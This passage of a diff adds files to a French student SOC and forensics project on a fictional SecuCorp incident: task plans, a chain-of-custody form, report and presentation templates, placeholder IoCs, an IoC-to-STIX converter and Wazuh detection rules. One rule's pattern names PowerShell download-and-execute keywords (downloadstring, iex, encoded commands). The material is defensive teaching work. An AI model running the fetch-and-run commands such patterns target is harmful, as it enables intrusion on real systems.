+| T-48 | Appliquer le confinement | S | L | T-47 | chaque action horodatée dans la timeline | captures |
+
+\* Relecture de Soufiane **seulement après** le tag `investigation-gelee`.
+
+## J6 — Partie C
+
+| ID | Tâche | R | V | Dépend de | Critère d'acceptation | Preuve |
+|---|---|---|---|---|---|---|
+| T-49 | Analyse mémoire (processus, réseau, injections, identifiants) | L | S* | T-46 | fiche `M-nn` remplie, chaque constat prouvé | `memoire-EV-001.md` |
+| T-50 | Artefacts Windows | L | S* | T-46 | Prefetch, Amcache, ShimCache, Run, services, tâches, EVTX, MFT, LNK traités | `disque-EV-005.md` |
+| T-51 | Artefacts Linux | L | S* | T-46 | historique, cron, comptes, clés SSH, web, journaux traités | `disque-EV-006.md` |
+| T-52 | Fichiers malveillants : hash, statique, YARA, VirusTotal (hash) | L | S* | T-50, T-51 | tableau complet | `fichiers-suspects.md` |
+| T-53 | Plaso sur les deux disques | L | S* | T-46 | `.plaso` + CSV hachés | `reports/plaso/` |
+| T-54 | Timeline unifiée (phases, MITRE, preuve par ligne) | L | S* | T-49…T-53 | chaque ligne a une preuve `EV-nnn` | `L4` |
+| T-55 | Tableau des IoC + STIX | L | S* | T-54 | ≥ 1 IoC par type exigé | `L5` |
+| T-56 | Tag `investigation-gelee` | L | S | T-54, T-55 | tag poussé | tag |
+| T-57 | Révélation, vérification des sceaux, tableau joué / détecté | S | L | T-56 | hashes identiques | `PS-5-01`, `joue-vs-detecte.md` |
+| T-58 | Règles IoC 1002xx + listes CDB, tests de déclenchement | L | S | T-55, T-48 | 5 captures `PC4-5` | commit |
+| T-59 | Hash après analyse des originaux et copies | L | S | fin des analyses | « ORIGINAUX INCHANGÉS » | `PC1-9` |
+
+## J7 — Rapport et soutenance
+
+| ID | Tâche | R | V | Dépend de | Critère d'acceptation | Preuve |
+|---|---|---|---|---|---|---|
+| T-60 | Rapport §3, §4, §5, §6, §7, §9 | L | S | T-59 | chaque affirmation renvoie à une preuve | `rapport/` |
+| T-61 | Rapport §2, §8 (calque ATT&CK Navigator), §10, §11, §12 | S | L | T-57 | idem | `rapport/` |
+| T-62 | §1 Résumé exécutif (1 page, non technique) | S | L | T-60, T-61 | relu par une personne hors projet | `rapport/` |
+| T-63 | §13 Leçons apprises, §14 Annexes | L+S | — | T-57 | | `rapport/` |
+| T-64 | Mise en page, export PDF 20-35 pages, L2 et L6 en PDF | L | S | T-60…T-63 | [[Checklist-livrables]] cochée | `livrables/L1/` |
+| T-65 | Support de soutenance + 2 répétitions chronométrées | S | L | T-64 | ≤ 20 min | `livrables/L7/` |
+
+
+==================== ./04-Livrables/Fiche-chaine-tracabilite.md ====================
+
+---
+titre: Fiche de chaîne de traçabilité (modèle, L6)
+tags: [forensique, livrable-L6, chain-of-custody]
+---
+
+# Fiche de chaîne de traçabilité — modèle
+
+Une fiche **par preuve** : copier ce modèle dans `forensique/custody/EV-nnn.md`, remplir, exporter en PDF (livrable **L6**). Toutes les heures en UTC.
+
+---
+
+## FICHE DE CHAÎNE DE TRAÇABILITÉ — `EV-___`
+
+**Incident :** INC-2026-001 — SecuCorp  **Classification :** Confidentiel — exercice pédagogique
+
+### 1. Identification de la preuve
+
+| Champ | Valeur |
+|---|---|
+| Identifiant | `EV-___` |
+| Type | ☐ mémoire ☐ disque ☐ capture réseau ☐ journaux ☐ fichier |
+| Description | |
+| Machine source (nom, IP labo) | |
+| Système d'exploitation | |
+| État de la machine à l'acquisition | ☐ en marche ☐ suspendue ☐ éteinte |
+| Nom du fichier | `EV-___ _<machine>_<type>_<AAAAMMJJ>.<ext>` |
+| Taille (octets) | |
+
+### 2. Acquisition
+
+| Champ | Valeur |
+|---|---|
+| Acquise par | |
+| Témoin | |
+| Début / fin (UTC) | |
+| Lieu (PC hôte) | |
+| Méthode et outil (version) | ex. suspension VMware Workstation 17.x → `.vmem` + `.vmss` |
+| Commande exacte | |
+| Impact de l'acquisition sur la machine | ex. aucun processus lancé dans la VM |
+| **SHA-256 à l'acquisition** | |
+| Support de stockage | ex. disque externe « PREUVES-01 », n° de série ___ |
+
+### 3. Mouvements (chaque copie, transfert ou remise)
+
+| # | Date-heure (UTC) | De (nom, signature) | À (nom, signature) | Motif | Support | SHA-256 vérifié | Identique ? |
+|---|---|---|---|---|---|---|---|
+| 1 | | | | copie vers support externe | | | ☐ oui ☐ non |
+| 2 | | Soufiane Majd | Louki {{nom}} | remise pour analyse | | | ☐ oui ☐ non |
+| 3 | | Louki | `/evidence/original` (forensic) | réception, `chattr +i` | | | ☐ oui ☐ non |
+
+### 4. Copies de travail dérivées
+
+| Copie | Commande de dérivation | SHA-256 | Date (UTC) |
+|---|---|---|---|
+| `EV-___ _WORK.raw` | `qemu-img convert -f vmdk -O raw …` | | |
+
+### 5. Analyses réalisées
+
+| Date (UTC) | Analyste | Outil (version) | Sur (original / copie) | Sortie |
+|---|---|---|---|---|
+| | | | copie | |
+
+### 6. Vérification finale
+
+| Champ | Valeur |
+|---|---|
+| Date (UTC) | |
+| SHA-256 de l'original après analyse | |
+| Identique au SHA-256 d'acquisition | ☐ oui ☐ non (si non : explication) |
+| Lieu de conservation finale | |
+| Destruction prévue | ☐ à la fin du module ☐ autre : |
+
+Signatures : Louki {{nom}} ______  Soufiane Majd ______
+
+
+==================== ./04-Livrables/Modele-rapport-incident.md ====================
+
+---
+titre: Modèle du rapport d'incident (L1)
+tags: [siem, livrable-L1, rapport]
+---
+
+# Modèle du rapport d'incident — L1
+
+**Format :** PDF, **20 à 35 pages hors annexes**. Structure **imposée** par le sujet (sections 1 à 14 ci-dessous, dans cet ordre).
+**Règles du sujet :** chaque affirmation appuyée par une preuve (capture, extrait de log, artefact, hash) ; horodatages en UTC avec fuseau d'origine des sources ; sources citées ; pas de plagiat.
+
+> [!tip] Comment citer une preuve dans le texte
+> Fin de phrase entre crochets : `[EV-005, Prefetch POWERSHELL.EXE-xxxx.pf ; Q-12 ; fig. 14]`. Chaque `Q-nn`, `M-nn`, `D-nn`, `EV-nnn` et chaque figure doit se retrouver en annexe.
+
+Pages de garde : titre « Rapport d'incident INC-2026-001 — SecuCorp », module, auteurs (Louki {{nom}}, Soufiane Majd), date, classification « Confidentiel — exercice pédagogique », historique des versions, sommaire, liste des figures.
+
+---
+
+## 1. Résumé exécutif (1 page) — S, relu par L
+
+Pour un **non-technicien** (la direction de SecuCorp). Aucun sigle non expliqué, aucune commande.
+
+| Bloc | Contenu (2-4 phrases chacun) |
+|---|---|
+| Ce qui s'est passé | quand, comment l'attaquant est entré, ce qu'il a fait |
+| Ce qui a été touché | systèmes, comptes, données (fictives) |
+| Gravité | niveau (§10) et pourquoi |
+| Ce qui a été fait | détection, confinement, preuves préservées |
+| Ce qu'il faut faire | 3 décisions prioritaires (§12, court terme) |
+
+## 2. Contexte et périmètre — S (≈ 1,5 p.)
+
+SecuCorp, symptômes signalés (lenteurs, comptes verrouillés, fichiers modifiés), mission de l'équipe SOC, périmètre (7 VM, réseau labo isolé, ce qui est hors périmètre), règles d'engagement (isolement, dispositif d'attaque à l'aveugle et scellement, écart E-02), fuseaux horaires des sources. Figure : schéma du labo.
+
+## 3. Architecture du SIEM déployé — L (≈ 3 p.)
+
+Reprendre [[Dossier-architecture]] en version courte : composants Wazuh, flux et ports, matrice des sources (A2), tableau des 12 détections avec MITRE (A3), tableau de bord (A4, capture `PA4-2-01`), choix et limites. Le détail d'installation va en **L2**.
+
+## 4. Méthodologie d'investigation — L (≈ 2 p.)
+
+Démarche (cycle NIST SP 800-61 : préparation, détection et analyse, confinement, éradication, récupération, retour d'expérience), outils et versions (tableau), ordre de volatilité, **chaîne de traçabilité** (hash à chaque étape, originaux immuables, copies de travail, fiches L6), conventions (UTC, identifiants `Q`/`M`/`D`/`EV`), dispositif à l'aveugle.
+
+## 5. Détection de l'incident — L (≈ 2 p.)
+
+Premières alertes déclenchées (tableau : heure, règle, machine, description), premier constat, délai de détection (MTTD), triage : nombre d'alertes, VP / FP / TEST, priorisation. Capture du tableau de bord sur la plage de l'attaque.
+
+## 6. Analyse détaillée — L (+ S après révélation) (≈ 8-10 p.)
+
+Organisée **par phase d'attaque**, pas par outil. Pour chaque phase : ce qui s'est passé, les preuves SIEM (`Q-nn`, captures), les preuves forensiques (`M-nn`, `D-nn`), la conclusion. Sous-parties attendues :
+
+- 6.1 Investigation depuis le SIEM (pivots IP → compte → machine → processus, schéma d'investigation)
+- 6.2 Analyse mémoire de `pc-user`
+- 6.3 Analyse du disque de `pc-user`
+- 6.4 Analyse du disque de `srv-web`
+- 6.5 Fichiers malveillants (hash, statique, YARA, VirusTotal)
+- 6.6 Vérification après révélation : joué / détecté / retrouvé (synthèse du tableau, détail en annexe)
+
+## 7. Chronologie de l'attaque — L (≈ 2-3 p.)
+
+Tableau condensé (≈ 20-40 lignes) tiré de L4 + **schéma** (diagramme de Gantt ou frise, [[PC4-Timeline-IoC#PC4-2 — Timeline unifiée]]). Phases du sujet clairement identifiées.
+
+## 8. Cartographie MITRE ATT&CK — S (≈ 2 p.)
+
+| Tactique | Technique (ID) | Observée où | Preuve | Détectée par le SIEM ? |
+|---|---|---|---|---|
+
+Figure : **calque ATT&CK Navigator** (techniques observées colorées, techniques détectées en vert, non détectées en rouge) exporté en image ; le `.json` du calque va en annexe.
+
+## 9. Indicateurs de compromission — L (≈ 1,5 p.)
+
+Tableau L5 (modèle du sujet : Type, Valeur, Source de la preuve, Contexte), puis réinjection dans Wazuh (listes CDB, règles 1002xx) et **preuve de déclenchement** (captures `PC4-5`).
+
+## 10. Impact — S (≈ 1,5 p.)
+
+Données (fichiers fictifs consultés, exfiltrés, modifiés : volumes Zeek), systèmes, comptes. **Évaluation de la gravité** avec une grille explicite :
+
+| Critère | Faible | Moyen | Élevé | Critique |
+|---|---|---|---|---|
+| Comptes | utilisateur | plusieurs utilisateurs | compte à privilèges | administrateur du domaine |
+| Systèmes | 1 poste | serveur applicatif | plusieurs serveurs | contrôleur de domaine |
+| Données | aucune | internes | confidentielles consultées | confidentielles exfiltrées |
+| Disponibilité | aucune | dégradée | interruption partielle | interruption totale |
+
+## 11. Confinement, éradication et récupération — S (≈ 2 p.)
+
+Ce qui a été **proposé** (B3), dans quel ordre, ce qui a été **appliqué après acquisition**, avec heures UTC et preuves ; éradication (persistances retirées, une par une) ; récupération (restauration `J0-reference` ou reconstruction, réinitialisation des mots de passe, `krbtgt` si besoin) ; critères de retour à la normale.
+
+## 12. Recommandations et mesures correctives — S (≈ 2 p.)
+
+| Horizon | Mesure | Faiblesse corrigée (preuve) | Effort | Priorité |
+|---|---|---|---|---|
+| Court terme (< 1 mois) | | | | |
+| Moyen terme (1-6 mois) | | | | |
+| Long terme (> 6 mois) | | | | |
+
+Inclure les **règles à créer** pour chaque action non détectée (tableau joué / détecté).
+
+## 13. Leçons apprises — L + S (≈ 1 p.)
+
+Ce qui a bien fonctionné, ce qui a manqué (sources, règles, outils, organisation), écarts entre le joué et le détecté, ce que l'équipe referait autrement.
+
+## 14. Annexes (hors pagination) — L + S
+
+A. Requêtes SIEM (`requetes.md` complet) · B. Commandes forensiques et sorties clés · C. Extraits de logs · D. Registre des preuves et **hashes avant/après** · E. Tableau joué / détecté · F. Règles Wazuh (extrait) · G. Calque ATT&CK Navigator · H. Bibliographie (documentation Wazuh, Volatility, MITRE ATT&CK, NIST SP 800-61 et 800-86, outils utilisés).
+
+---
+
+## Budget de pages (cible : 28 p.)
+
+| § | 1 | 2 | 3 | 4 | 5 | 6 | 7 | 8 | 9 | 10 | 11 | 12 | 13 |
+|---|---|---|---|---|---|---|---|---|---|---|---|---|---|
+| Pages | 1 | 1,5 | 3 | 2 | 2 | 9 | 2,5 | 2 | 1,5 | 1,5 | 2 | 2 | 1 |
+
+Si ça déborde : couper des mots et passer des captures en annexe, **pas** réduire la police (corps 11 pt).
+
+
+==================== ./04-Livrables/Modeles-timeline-IoC.md ====================
+
+---
+titre: Modèles de timeline (L4) et d'IoC (L5)
+tags: [forensique, livrable-L4, livrable-L5]
+---
+
+# Modèles de timeline (L4) et d'IoC (L5)
+
+Fichiers fournis dans `04-Livrables/modeles/` : `timeline.csv`, `ioc.csv` (lignes d'exemple à remplacer), `ioc_to_stix.py`, `secucorp_ioc_rules.xml`. Procédure : [[PC4-Timeline-IoC]].
+
+## Timeline — `timeline.csv` (L4)
+
+Le sujet exige pour chaque événement : **horodatage (UTC), source, description, preuve associée**. Colonnes :
+
+| Colonne | Contenu | Exemple |
+|---|---|---|
+| `id` | identifiant | `TL-014` |
+| `horodatage_utc` | ISO 8601 | `2026-12-15T14:31:02Z` |
+| `fuseau_origine_source` | fuseau de l'horloge qui a produit l'événement | `UTC (FIM Wazuh)` |
+| `source` | SIEM / Mémoire / Disque / Réseau | `Disque` |
+| `machine` | | `srv-web` |
+| `compte` | | `www-data` |
+| `phase` | reconnaissance, accès initial, exécution, persistance, élévation, mouvement latéral, exfiltration, impact | `Persistance` |
+| `description` | une phrase factuelle | |
+| `mitre` | ID technique (plusieurs : séparer par `;`) | `T1505.003` |
+| `preuve_ev` | preuve(s) | `EV-006` |
+| `artefact_ou_requete` | où exactement | `MFT ext4 / alerte 100111` |
+| `reference` | capture ou constat | `PC3-5-02` |
+| `confiance` | haute / moyenne / faible | `haute` |
+
+Livrer aussi une version `.xlsx` (filtres, figeage de la 1ʳᵉ ligne, mise en couleur par phase).
+
+## IoC — `ioc.csv` (L5)
+
+Colonnes du sujet (**Type, Valeur, Source de la preuve, Contexte**) + compléments :
+
+| Colonne | Contenu |
+|---|---|
+| `id` | `IOC-01` |
+| `type` | `ipv4`, `sha256`, `fichier`, `compte`, `registre`, `tache` (ou `domaine`, `url`) |
+| `valeur` | valeur exacte |
+| `source_preuve` | Logs web, Disque, AD, Registre, Mémoire, Zeek |
+| `preuve_ev` | `EV-nnn` |
+| `contexte` | rôle dans l'attaque |
+| `premiere_vue_utc`, `derniere_vue_utc` | |
+| `mitre` | séparer par `;` |
+| `confiance` | haute / moyenne / faible |
+| `action_siem` | liste CDB ou règle créée |
+
+Conversion STIX 2.1 : `python3 ioc_to_stix.py ioc.csv ioc_INC-2026-001_stix.json` (testé : produit un `Bundle` avec un `Indicator` par IoC, un `AttackPattern` par technique et les relations `indicates`).
+
+
+==================== ./04-Livrables/Plan-soutenance.md ====================
+
+---
+titre: Plan de la soutenance (L7)
+tags: [siem, livrable-L7, soutenance]
+---
+
+# Soutenance — 20 minutes
+
+Format : PDF ou PPTX (L7). Environ **16 diapositives**. Les deux parlent, chacun sur ce qu'il a fait.
+
+| Min. | Diapo | Contenu | Qui |
+|---|---|---|---|
+| 0:00 | 1 | Titre, équipe, SecuCorp | S |
+| 0:30 | 2 | Mission et symptômes ; ce que vous allez voir | S |
+| 1:30 | 3 | Architecture du labo (schéma), isolation, répartition sur 2 PC | L |
+| 3:00 | 4 | Wazuh : sources collectées (matrice A2) | L |
+| 4:00 | 5 | 12 détections et leur couverture MITRE (vue MITRE de Wazuh) | L |
+| 5:00 | 6 | Tableau de bord SOC (capture pendant l'attaque) | L |
+| 6:00 | 7 | Dispositif à l'aveugle : scénario scellé par hash | S |
+| 7:00 | 8 | Détection et triage : premières alertes, VP / FP, MTTD | L |
+| 8:30 | 9 | Investigation SIEM : graphe de pivots, accès initial | L |
+| 10:00 | 10 | Acquisition et chaîne de traçabilité (hash avant/après) | S |
+| 11:30 | 11 | Mémoire : le constat le plus fort (capture Volatility) | L |
+| 12:30 | 12 | Disque : persistance et webshell (captures) | L |
+| 13:30 | 13 | Chronologie (Gantt) et cartographie ATT&CK | S |
+| 15:00 | 14 | Joué / détecté : ce que le SIEM a raté et pourquoi | S |
+| 16:30 | 15 | Impact, confinement, recommandations court/moyen/long terme | S |
+| 18:00 | 16 | Leçons apprises + questions | L + S |
+| 18:30 | — | **Marge** (questions ou démo de 1 min : une règle IoC qui se déclenche) | |
+
+Règles : une idée par diapositive, une preuve visible sur chaque diapositive technique, heures en UTC. Deux répétitions chronométrées (T-65). Préparer 3 diapositives de réserve : détail d'une règle XML, commande Volatility, fiche de traçabilité.
+
+
+==================== ./04-Livrables/modeles/ioc.csv ====================
+
+id,type,valeur,source_preuve,preuve_ev,contexte,premiere_vue_utc,derniere_vue_utc,mitre,confiance,action_siem
+IOC-01,ipv4,10.20.99.66,Logs web (Apache) + Zeek,EV-004 / EV-003,Source de l'attaque (exemple à remplacer),2026-12-15T13:58:41Z,2026-12-15T17:02:10Z,T1190,haute,CDB secucorp-ioc-ip + règle 100201
+IOC-02,sha256,0000000000000000000000000000000000000000000000000000000000000000,Disque,EV-006,Webshell (exemple à remplacer),2026-12-15T14:30:58Z,2026-12-15T14:30:58Z,T1505.003,haute,règle 100202 (FIM sha256)
+IOC-03,fichier,/var/www/html/dvwa/hackable/uploads/exemple.php,Disque,EV-006,Persistance web (exemple à remplacer),2026-12-15T14:30:58Z,2026-12-15T14:30:58Z,T1505.003,haute,règle 100203
+IOC-04,compte,SECUCORP\exemple,AD,EV-004,Compte compromis (exemple à remplacer),2026-12-15T15:10:00Z,2026-12-15T16:45:00Z,T1078.002,moyenne,règle 100204
+IOC-05,registre,HKLM\Software\Microsoft\Windows\CurrentVersion\Run\Exemple,Registre,EV-005,Persistance (exemple à remplacer),2026-12-15T15:20:00Z,2026-12-15T15:20:00Z,T1547.001,haute,règle 100205
+IOC-06,tache,\Exemple,Disque,EV-005,Persistance (exemple à remplacer),2026-12-15T15:25:00Z,2026-12-15T15:25:00Z,T1053.005,haute,règle 100206
+
+
+==================== ./04-Livrables/modeles/ioc_to_stix.py ====================
+
+#!/usr/bin/env python3
+"""Convertit ioc.csv (tableau des IoC de l'incident) en bundle STIX 2.1 (livrable L5).
+
+Usage :  pip install stix2
+         python3 ioc_to_stix.py ioc.csv ioc_stix.json
+
+Colonnes attendues : id,type,valeur,source_preuve,preuve_ev,contexte,
+premiere_vue_utc,derniere_vue_utc,mitre,confiance,action_siem
+Types gérés : ipv4, sha256, fichier, compte, registre, tache, domaine, url
+"""
+import csv
+import sys
+
+from stix2 import Bundle, Identity, Indicator, Relationship, AttackPattern, ExternalReference
+
+
+def esc(v: str) -> str:
+    """Échappe une valeur pour un motif STIX (antislash et apostrophe)."""
+    return v.replace("\\", "\\\\").replace("'", "\\'")
+
+
+def pattern_for(t: str, v: str) -> str:
+    t = t.strip().lower()
+    if t == "ipv4":
+        return f"[ipv4-addr:value = '{esc(v)}']"
+    if t == "sha256":
+        return f"[file:hashes.'SHA-256' = '{esc(v.lower())}']"
+    if t == "fichier":
+        name = v.replace("\\", "/").rsplit("/", 1)[-1]
+        return f"[file:name = '{esc(name)}']"
+    if t == "compte":
+        return f"[user-account:user_id = '{esc(v.split(chr(92))[-1])}']"
+    if t == "registre":
+        return f"[windows-registry-key:key = '{esc(v)}']"
+    if t == "tache":
+        # pas d'objet STIX « tâche planifiée » : on décrit le processus schtasks qui la crée
+        return f"[process:command_line LIKE '%{esc(v)}%']"
+    if t == "domaine":
+        return f"[domain-name:value = '{esc(v)}']"
+    if t == "url":
+        return f"[url:value = '{esc(v)}']"
+    raise ValueError(f"type d'IoC non géré : {t}")
+
+
+CONF = {"haute": 85, "moyenne": 50, "faible": 15}
+
+
+def main(src: str, dst: str) -> None:
+    author = Identity(name="SOC SecuCorp (projet de fin de module)", identity_class="organization")
+    objects, patterns = [author], {}
+    with open(src, newline="", encoding="utf-8") as f:
+        for row in csv.DictReader(f):
+            ind = Indicator(
+                name=f"{row['id']} — {row['contexte']}",
+                description=f"Source : {row['source_preuve']} ({row['preuve_ev']}). Action SIEM : {row['action_siem']}",
+                pattern=pattern_for(row["type"], row["valeur"]),
+                pattern_type="stix",
+                valid_from=row["premiere_vue_utc"],
+                confidence=CONF.get(row["confiance"].strip().lower(), 50),
+                created_by_ref=author.id,
+                labels=["malicious-activity"],
+            )
+            objects.append(ind)
+            for tid in filter(None, (x.strip() for x in row["mitre"].split(";"))):
+                if tid not in patterns:
+                    patterns[tid] = AttackPattern(
+                        name=tid,
+                        external_references=[ExternalReference(source_name="mitre-attack", external_id=tid)],
+                    )
+                    objects.append(patterns[tid])
+                objects.append(Relationship(ind, "indicates", patterns[tid]))
+    with open(dst, "w", encoding="utf-8") as out:
+        out.write(Bundle(objects=objects, allow_custom=False).serialize(pretty=True))
+    print(f"{len(objects)} objets STIX écrits dans {dst}")
+
+
+if __name__ == "__main__":
+    if len(sys.argv) != 3:
+        sys.exit(__doc__)
+    main(sys.argv[1], sys.argv[2])
+
+
+==================== ./04-Livrables/modeles/secucorp_ioc_rules.xml ====================
+
+<!--
+  SecuCorp — règles issues des IoC de l'incident (partie C5)
+  Fichier : /var/ossec/etc/rules/secucorp_ioc_rules.xml   Plage : 100200-100299
+  Remplacer chaque valeur « EXEMPLE » par l'IoC réel du tableau ioc.csv.
+  Listes CDB à déclarer dans ossec.conf, section <ruleset> :
+      <list>etc/lists/secucorp-ioc-ip</list>
+      <list>etc/lists/secucorp-ioc-hash</list>
+-->
+
+<group name="secucorp,ioc,">
+
+  <!-- IOC IP : requêtes web, SSH, Zeek (liste CDB) -->
+  <rule id="100201" level="12">
+    <if_sid>31100</if_sid>
+    <list field="srcip" lookup="address_match_key">etc/lists/secucorp-ioc-ip</list>
+    <description>IoC INC-2026-001 : requête web depuis une IP malveillante connue ($(srcip))</description>
+    <mitre><id>T1190</id></mitre>
+  </rule>
+
+  <rule id="100207" level="12">
+    <if_group>sshd</if_group>
+    <list field="srcip" lookup="address_match_key">etc/lists/secucorp-ioc-ip</list>
+    <description>IoC INC-2026-001 : activité SSH depuis une IP malveillante connue ($(srcip))</description>
+    <mitre><id>T1078</id></mitre>
+  </rule>
+
+  <rule id="100208" level="12">
+    <if_sid>100125</if_sid>
+    <list field="id.resp_h" lookup="address_match_key">etc/lists/secucorp-ioc-ip</list>
+    <description>IoC INC-2026-001 : connexion de $(id.orig_h) vers une IP malveillante connue ($(id.resp_h))</description>
+    <mitre><id>T1071</id></mitre>
+  </rule>
+
+  <rule id="100209" level="12">
+    <if_sid>100125</if_sid>
+    <list field="id.orig_h" lookup="address_match_key">etc/lists/secucorp-ioc-ip</list>
+    <description>IoC INC-2026-001 : connexion depuis une IP malveillante connue ($(id.orig_h)) vers $(id.resp_h)</description>
+    <mitre><id>T1071</id></mitre>
+  </rule>
+
+  <!-- Windows écrit l'IP sous la forme 10.x ou ::ffff:10.x : expression régulière plutôt que liste -->
+  <rule id="100210" level="12">
+    <if_group>windows</if_group>
+    <field name="win.eventdata.ipAddress" type="pcre2">(^|:)10\.20\.99\.66$</field>
+    <description>IoC INC-2026-001 : authentification Windows depuis une IP malveillante connue</description>
+    <mitre><id>T1078</id></mitre>
+  </rule>
+
+  <!-- IOC hash : fichier déposé dont le SHA-256 est connu (⚠ nom du champ FIM à vérifier : sha256_after) -->
+  <rule id="100202" level="14">
+    <if_sid>550,554</if_sid>
+    <list field="sha256_after" lookup="match_key">etc/lists/secucorp-ioc-hash</list>
+    <description>IoC INC-2026-001 : fichier au hash malveillant connu déposé : $(file)</description>
+    <mitre><id>T1505.003</id></mitre>
+  </rule>
+
+  <!-- IOC nom de fichier / chemin -->
+  <rule id="100203" level="13">
+    <if_sid>550,554</if_sid>
+    <field name="file" type="pcre2">(?i)/EXEMPLE\.php$</field>
+    <description>IoC INC-2026-001 : nom de fichier du webshell réapparu : $(file)</description>
+    <mitre><id>T1505.003</id></mitre>
+  </rule>
+
+  <!-- IOC compte compromis -->
+  <rule id="100204" level="10">
+    <if_group>windows</if_group>
+    <field name="win.system.eventID">^4624$|^4625$|^4768$|^4769$|^4776$</field>
+    <field name="win.eventdata.targetUserName" type="pcre2">(?i)^(EXEMPLE_COMPTE1|EXEMPLE_COMPTE2)$</field>
+    <description>IoC INC-2026-001 : utilisation d'un compte compromis ($(win.eventdata.targetUserName)) depuis $(win.eventdata.ipAddress)</description>
+    <mitre><id>T1078.002</id></mitre>
+  </rule>
+
+  <!-- IOC clé de registre (Sysmon 13) — ⚠ nom du groupe à vérifier (sysmon_event_13 ou sysmon_event13) -->
+  <rule id="100205" level="13">
+    <if_group>sysmon_event_13</if_group>
+    <field name="win.eventdata.targetObject" type="pcre2">(?i)\\CurrentVersion\\Run\\EXEMPLE$</field>
+    <description>IoC INC-2026-001 : clé de persistance connue recréée sur $(win.system.computer)</description>
+    <mitre><id>T1547.001</id></mitre>
+  </rule>
+
+  <!-- IOC tâche planifiée -->
+  <rule id="100206" level="13">
+    <if_group>windows</if_group>
+    <field name="win.system.eventID">^4698$</field>
+    <field name="win.eventdata.taskName" type="pcre2">(?i)\\EXEMPLE$</field>
+    <description>IoC INC-2026-001 : tâche planifiée connue recréée sur $(win.system.computer)</description>
+    <mitre><id>T1053.005</id></mitre>
+  </rule>
+
+</group>
+
+
+==================== ./04-Livrables/modeles/secucorp_rules.xml ====================
+
+<!--
+  SecuCorp — règles de détection Wazuh (partie A3)
+  Fichier : /var/ossec/etc/rules/secucorp_rules.xml
+  Plage d'ID : 100100-100199 (voir Valeurs-de-reference §9)
+  Chaque détection porte une technique MITRE ATT&CK.
+  ⚠ À VÉRIFIER après déploiement : chaque règle doit être déclenchée par son test (PA3-5).
+-->
+
+<group name="secucorp,">
+
+  <!-- ===================== Briques (niveau 5) ===================== -->
+
+  <!-- Échec d'authentification Windows / AD : 4625 (ouverture de session), 4771 (pré-auth Kerberos), 4776 (NTLM) -->
+  <rule id="100120" level="5">
+    <if_group>windows</if_group>
+    <field name="win.system.eventID">^4625$|^4771$|^4776$</field>
+    <field name="win.eventdata.status" negate="yes">^0x0$</field>
+    <description>SecuCorp brique : échec d'authentification Windows ($(win.eventdata.targetUserName) depuis $(win.eventdata.ipAddress))</description>
+    <group>authentication_failed,</group>
+  </rule>
+
+  <!-- Échec d'authentification SSH -->
+  <rule id="100122" level="5">
+    <if_group>authentication_failed</if_group>
+    <program_name>^sshd</program_name>
+    <description>SecuCorp brique : échec SSH depuis $(srcip)</description>
+  </rule>
+
+  <!-- Événement Zeek (conn.log, http.log, dns.log en JSON) -->
+  <rule id="100125" level="0">
+    <decoded_as>json</decoded_as>
+    <field name="uid">^C\w+</field>
+    <field name="id.orig_h">\.</field>
+    <description>SecuCorp brique : événement réseau Zeek</description>
+    <group>zeek,</group>
+  </rule>
+
+  <!-- ===================== D1 — Brute force SSH ===================== -->
+  <rule id="100101" level="10" frequency="8" timeframe="120" ignore="60">
+    <if_matched_sid>100122</if_matched_sid>
+    <same_srcip />
+    <description>Brute force SSH : au moins 8 échecs en 120 s depuis $(srcip)</description>
+    <mitre><id>T1110.001</id></mitre>
+    <group>authentication_failures,brute_force,</group>
+  </rule>
+
+  <!-- ===================== D2 — Brute force / pulvérisation Windows-AD ===================== -->
+  <rule id="100102" level="10" frequency="8" timeframe="120" ignore="60">
+    <if_matched_sid>100120</if_matched_sid>
+    <same_field>win.eventdata.ipAddress</same_field>
+    <description>Brute force ou pulvérisation de mots de passe Windows/AD : au moins 8 échecs en 120 s depuis $(win.eventdata.ipAddress)</description>
+    <mitre><id>T1110.001</id><id>T1110.003</id></mitre>
+    <group>authentication_failures,brute_force,</group>
+  </rule>
+
+  <!-- ===================== D3 — Succès après échecs ===================== -->
+  <rule id="100103" level="13" timeframe="600">
+    <if_group>authentication_success</if_group>
+    <if_matched_sid>100101</if_matched_sid>
+    <same_srcip />
+    <description>Connexion réussie après un brute force depuis $(srcip) (compte $(dstuser))</description>
+    <mitre><id>T1110</id><id>T1078</id></mitre>
+    <group>brute_force_success,</group>
+  </rule>
+
+  <rule id="100130" level="13" timeframe="600">
+    <if_group>windows</if_group>
+    <field name="win.system.eventID">^4624$</field>
+    <if_matched_sid>100102</if_matched_sid>
+    <same_field>win.eventdata.ipAddress</same_field>
+    <description>Ouverture de session Windows réussie après un brute force depuis $(win.eventdata.ipAddress) (compte $(win.eventdata.targetUserName))</description>
+    <mitre><id>T1110</id><id>T1078.002</id></mitre>
+    <group>brute_force_success,</group>
+  </rule>
+
+  <!-- ===================== D4 — Création de compte ===================== -->
+  <rule id="100104" level="8">
+    <if_group>windows</if_group>
+    <field name="win.system.eventID">^4720$</field>
+    <description>Compte créé : $(win.eventdata.targetUserName) par $(win.eventdata.subjectUserName) sur $(win.system.computer)</description>
+    <mitre><id>T1136.002</id></mitre>
+    <group>account_created,</group>
+  </rule>
+
+  <!-- ⚠ 5902 = « New user added to the system » (useradd) dans le jeu de règles Wazuh : à vérifier -->
+  <rule id="100131" level="8">
+    <if_sid>5902</if_sid>
+    <description>Compte Linux créé sur $(agent.name)</description>
+    <mitre><id>T1136.001</id></mitre>
+    <group>account_created,</group>
+  </rule>
+
+  <!-- ===================== D5 — Ajout à un groupe privilégié ===================== -->
+  <rule id="100105" level="12">
+    <if_group>windows</if_group>
+    <field name="win.system.eventID">^4728$|^4732$|^4756$</field>
+    <field name="win.eventdata.targetUserName" type="pcre2">(?i)^(domain admins|admins du domaine|enterprise admins|administrateurs de l'entreprise|schema admins|administrators|administrateurs|account operators|backup operators|remote desktop users|gg-it-support)$</field>
+    <description>Ajout au groupe privilégié $(win.eventdata.targetUserName) : $(win.eventdata.memberName) par $(win.eventdata.subjectUserName)</description>
+    <mitre><id>T1098</id></mitre>
+    <group>privilege_escalation,</group>
+  </rule>
+
+  <!-- ===================== D6 — PowerShell encodé / en mémoire ===================== -->
+  <rule id="100106" level="12">
+    <if_group>sysmon_event1</if_group>
+    <field name="win.eventdata.image" type="pcre2">(?i)\\(powershell|pwsh)\.exe$</field>
+    <field name="win.eventdata.commandLine" type="pcre2">(?i)(\s-(e|ec|en|enc|enco|encod|encodedcommand)\s+[a-z0-9+/=]{20,}|downloadstring|downloadfile|iex\s*\(|invoke-expression|frombase64string|-w(indowstyle)?\s+hidden)</field>
